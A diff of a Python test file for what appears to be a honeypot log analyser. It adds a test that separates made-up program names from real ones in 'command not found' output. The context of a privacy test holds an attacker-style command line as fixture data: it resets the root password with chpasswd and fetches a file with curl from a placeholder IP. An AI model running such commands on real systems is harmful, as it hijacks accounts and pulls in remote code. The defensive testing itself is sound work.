@@ -32,6 +32,11 @@ def test_files_every_server_has():
     assert [g["key"] for g in found] == ["missing /proc/self/stat"]
 
 
+def test_made_up_programs_are_not_missed():
+    said = "bash: line 1: lockr: command not found\nbash: line 1: xxxxxx: command not found\nbash: line 2: ifconfig: command not found"
+    assert [g["key"] for g in r.leads([cmd("lockr; xxxxxx; ifconfig", said, "127")], {})] == ["wanted ifconfig"]
+
+
 def test_nothing_private_is_sent():
     events = [{"type": "auth_attempt", "t_ms": "0", "password": "hunter2-x", "success": "true"},
               cmd("echo root:S3cretPw|chpasswd; curl http://198.51.100.7/a; ping 203.0.113.5; cat /etc/hostname", "shop-server-9\nhunter2-x")]
